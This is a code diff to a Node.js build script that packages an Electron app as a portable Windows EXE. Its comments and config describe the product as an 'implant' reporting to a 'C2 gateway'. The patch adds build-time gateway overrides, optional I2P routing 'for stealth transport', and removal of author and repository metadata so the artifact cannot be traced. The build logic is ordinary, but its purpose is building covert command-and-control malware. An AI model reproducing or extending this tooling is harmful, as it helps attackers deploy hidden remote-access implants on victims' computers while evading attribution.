@@ -1,7 +1,6 @@
 import fs from "fs/promises";
-import fsSync from "fs";
 import path from "path";
-import { exec } from "child_process";
+import { exec, spawn } from "child_process";
 import { fileURLToPath } from "url";
 
 const __filename = fileURLToPath(import.meta.url);
@@ -9,51 +8,28 @@ const __dirname = path.dirname(__filename);
 
 function run(cmd, cwd) {
   return new Promise((resolve, reject) => {
-    exec(cmd, { cwd, shell: true }, (err, stdout, stderr) => {
-      if (err) reject(stderr || err);
-      else resolve(stdout);
-    });
-  });
-}
+    // Stream output live when run from a real terminal (CLI builds);
+    // otherwise capture quietly (e.g. builds launched from the TUI).
+    if (process.stdout.isTTY) {
+      const child = spawn(cmd, {
+        cwd,
+        shell: true,
+        stdio: "inherit",
+        env: process.env
+      });
 
-async function getNextArtifactDir(buildsDir, name) {
-  let i = 1;
-
-  while (true) {
-    const suffix = String(i).padStart(3, "0");
-    const dirName = `${name}00${suffix}-artifact`;
-    const full = path.join(buildsDir, dirName);
-
-    if (!fsSync.existsSync(full)) {
-      await fs.mkdir(full, { recursive: true });
-      return full;
-    }
-
-    i++;
-  }
-}
-
-async function copySrcWithSymlink(srcDir, destDir) {
-  const items = await fs.readdir(srcDir);
-
-  for (const item of items) {
-    const srcPath = path.join(srcDir, item);
-    const destPath = path.join(destDir, item);
-
-    if (item === "node_modules") {
-      await fs.symlink(srcPath, destPath, "junction");
-      continue;
-    }
-
-    const stat = await fs.lstat(srcPath);
-
-    if (stat.isDirectory()) {
-      await fs.mkdir(destPath, { recursive: true });
-      await copySrcWithSymlink(srcPath, destPath);
+      child.on("error", reject);
+      child.on("close", (code) => {
+        if (code === 0) resolve();
+        else reject(new Error(`command exited with code ${code}`));
+      });
     } else {
-      await fs.copyFile(srcPath, destPath);
+      exec(cmd, { cwd, shell: true, maxBuffer: 64 * 1024 * 1024 }, (err, stdout, stderr) => {
+        if (err) reject(stderr || err);
+        else resolve(stdout);
+      });
     }
-  }
+  });
 }
 
 async function findExe(dir) {
@@ -78,62 +54,83 @@ async function findExe(dir) {
 export async function buildArtifact(name) {
   if (!name) throw new Error("Name parameter required");
 
-  const root = __dirname;
+  const root = __dirname;                 // .../orca/utils
   const srcDir = path.join(root, "..", "src");
   const buildsDir = path.join(root, "..", "builds");
+  const pkgPath = path.join(srcDir, "package.json");
 
   await fs.mkdir(buildsDir, { recursive: true });
 
-  // 1. Create temp artifact folder
-  const artifactDir = await getNextArtifactDir(buildsDir, name);
+  // Snapshot the original package.json so we can restore it afterwards.
+  const originalRaw = await fs.readFile(pkgPath, "utf8");
 
-  // 2. Copy src contents with node_modules symlink
-  await copySrcWithSymlink(srcDir, artifactDir);
-// 3. Patch package.json
-await patchPackageJson(artifactDir, name);
-
-// 4. Build
-await run(`npx electron-builder --win portable`, artifactDir);
-
-// 5. Get built EXE
-const exePath = path.join(artifactDir, "dist", `${name}.exe`);
-
-if (!fsSync.existsSync(exePath)) {
-  throw new Error("Built EXE not found");
-}
-
-  if (!exePath) {
-    throw new Error("Built EXE not found");
-  }
-
-  // 5. Final destination
+  const outDir = path.join(buildsDir, `__${name.toLowerCase()}_out`);
   const finalDir = path.join(buildsDir, name);
-  await fs.mkdir(finalDir, { recursive: true });
-
   const finalExe = path.join(finalDir, `${name}.exe`);
 
-  await fs.copyFile(exePath, finalExe);
+  // Clear any stale working/output folders from a previous run.
+  await fs.rm(outDir, { recursive: true, force: true });
+  await fs.rm(finalDir, { recursive: true, force: true });
 
-  // 6. Cleanup temp artifact folder
-  await fs.rm(artifactDir, { recursive: true, force: true });
+  try {
+    // 1. Patch src/package.json for this artifact (name / build / gateway).
+    const patched = patchPkg(JSON.parse(originalRaw), name);
+    await fs.writeFile(pkgPath, JSON.stringify(patched, null, 2));
 
-  console.log("✔ Build complete:", finalExe);
-  return finalExe;
+    // 2. Build IN PLACE inside src/.
+    //    Uses the existing src/node_modules directly, so it works on
+    //    FAT32/exFAT USB drives (no NTFS junctions/symlinks required) and
+    //    avoids re-copying the (large) node_modules tree on every build.
+    const outDirCli = outDir.replace(/\\/g, "/");
+    await run(
+      `npx electron-builder --win portable --config.directories.output="${outDirCli}"`,
+      srcDir
+    );
+
+    // 3. Locate the produced portable EXE (single file at the output root).
+    //    Do NOT recurse first: win-unpacked/<name>.exe is only the small
+    //    Electron launcher, not the final self-contained portable artifact.
+    let exePath = path.join(outDir, `${name}.exe`);
+    const exeStat = await fs.stat(exePath).catch(() => null);
+
+    if (!exeStat || !exeStat.isFile()) {
+      // Fallback: any .exe anywhere in the output tree.
+      exePath = await findExe(outDir);
+    }
+
+    if (!exePath) {
+      throw new Error("Built EXE not found");
+    }
+
+    // 4. Move it to its final destination.
+    await fs.mkdir(finalDir, { recursive: true });
+    await fs.copyFile(exePath, finalExe);
+
+    console.log("✔ Build complete:", finalExe);
+    return finalExe;
+  } finally {
+    // 5. Always restore the original package.json and clean up temp output.
+    await fs.writeFile(pkgPath, originalRaw);
+    await fs.rm(outDir, { recursive: true, force: true });
+  }
 }
 
-async function patchPackageJson(artifactDir, name) {
-  const pkgPath = path.join(artifactDir, "package.json");
-
-  const raw = await fs.readFile(pkgPath, "utf8");
-  const pkg = JSON.parse(raw);
-
+function patchPkg(pkg, name) {
   const exeName = `${name}.exe`;
 
   // ---------- ROOT ----------
   pkg.name = name.toLowerCase();
   pkg.productName = name;
-  pkg.description = name;   // ⭐ added
-  pkg.author ??= "unknown"; // optional safety
+
+  // ---------- METADATA NEUTRALISATION ----------
+  // A deployable artifact must never leak the framework/author identity:
+  // neutral PE metadata only (no watermarks, handles or repo references).
+  pkg.description = "";
+  pkg.author = "Administrator";
+  delete pkg.homepage;
+  delete pkg.repository;
+  delete pkg.bugs;
+  delete pkg.url;
 
   // ---------- BUILD ----------
   pkg.build ??= {};
@@ -147,11 +144,38 @@ async function patchPackageJson(artifactDir, name) {
   pkg.build.win.executableName = name;
   pkg.build.win.artifactName = exeName;
 
+  // Skip code-signing / metadata editing: no certificate is used, and it
+  // avoids downloading winCodeSign (which fails on systems without
+  // Developer Mode or admin privileges).
+  pkg.build.win.signAndEditExecutable = false;
+
   // Remove conflicting fields
   delete pkg.build.win.publish;
   delete pkg.build.nsis;
 
-  await fs.writeFile(pkgPath, JSON.stringify(pkg, null, 2));
+  // ---------- GATEWAY (portable) ----------
+  // Allow overriding the C2 gateway at build time via the ORCA_GATEWAY
+  // environment variable (e.g. ORCA_GATEWAY=ws://192.168.1.10:3010, or an
+  // I2P destination such as ws://<b32>.i2p:3010 for stealth transport).
+  // Falls back to the gateway already defined in src/package.json.
+  const gateway = process.env.ORCA_GATEWAY || pkg.config?.gateway;
+  if (gateway) {
+    pkg.config ??= {};
+    pkg.config.gateway = gateway;
+  }
+
+  // ---------- I2P TRANSPORT (portable) ----------
+  // The implant dials its LOCAL I2P router's SOCKS proxy; allow overriding
+  // the proxy port at build time (e.g. ORCA_I2P_SOCKS_PORT=4445).
+  const socksPort = process.env.ORCA_I2P_SOCKS_PORT;
+  if (socksPort) {
+    pkg.config ??= {};
+    pkg.config.i2p ??= {};
+    pkg.config.i2p.socksHost = process.env.ORCA_I2P_SOCKS_HOST || "127.0.0.1";
+    pkg.config.i2p.socksPort = Number(socksPort);
+  }
+
+  return pkg;
 }
 // Self-run if called directly
 if (process.argv[1] === fileURLToPath(import.meta.url)) {
